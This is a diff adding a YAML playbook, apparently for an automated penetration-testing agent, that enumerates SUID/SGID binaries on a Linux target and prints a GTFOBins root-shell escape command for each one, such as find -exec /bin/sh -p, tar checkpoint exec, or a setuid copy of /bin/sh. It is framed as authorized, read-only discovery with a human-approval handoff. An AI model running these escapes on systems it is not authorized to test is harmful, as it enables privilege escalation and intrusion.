@@ -1,0 +1,59 @@
+id: linux-suid-gtfobins
+match:
+  goal_type: post
+  asset_type: host
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "Read-only SUID/SGID discovery on authorized {host}: enumerates setuid/setgid binaries and maps each base name to its canonical GTFOBins escape command. The escape itself is not executed; the final handoff names the one authorized escape and the inverse to record before use."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        echo "--- suid ---"
+        find / -xdev -perm -4000 -type f 2>/dev/null | head -100
+        echo "--- sgid ---"
+        find / -xdev -perm -2000 -type f 2>/dev/null | head -100
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        find / -xdev -perm -4000 -type f 2>/dev/null | head -100 | while IFS= read -r path; do
+          base=$(basename "$path")
+          case "$base" in
+            awk) cmd='awk BEGIN{system("/bin/sh")}' ;;
+            bash|sh|dash) cmd="$base -p" ;;
+            cp) cmd='cp /bin/sh /tmp/sh0 && chmod u+s /tmp/sh0' ;;
+            env) cmd='env /bin/sh -p' ;;
+            find) cmd='find . -exec /bin/sh -p \; -quit' ;;
+            gdb) cmd='gdb -nx -ex "!sh" -ex quit' ;;
+            less|more) cmd="$base /etc/passwd then !sh" ;;
+            nano) cmd='nano -s /bin/sh' ;;
+            nmap) cmd='nmap --interactive then !sh' ;;
+            perl) cmd='perl -e exec /bin/sh' ;;
+            php) cmd='php -r pcntl_exec("/bin/sh")' ;;
+            python|python3) cmd="$base -c import_os_setuid_then_shell" ;;
+            ruby) cmd='ruby -e exec /bin/sh' ;;
+            strace) cmd='strace -o /dev/null /bin/sh -p' ;;
+            tar) cmd='tar --checkpoint=1 --checkpoint-action=exec=/bin/sh -cf /dev/null /dev/null' ;;
+            vim|vi) cmd="$base -c :!/bin/sh" ;;
+            *) continue ;;
+          esac
+          echo "suid_binary=$path gtfobins=$cmd"
+        done
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: 'GTFOBins escape to a root-owned shell'
+      inverse: 'shell-only; if a setuid copy or file is created: chmod u-s <path> && rm -f <path>'
+      objective: 'Authorize at most one SUID/GTFOBins escape from the printed candidates on {host}. The escape spawns a shell and changes no persistent state; if it creates a setuid copy or writes a file, record the inverse chmod u-s <path> && rm -f <path> before use.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
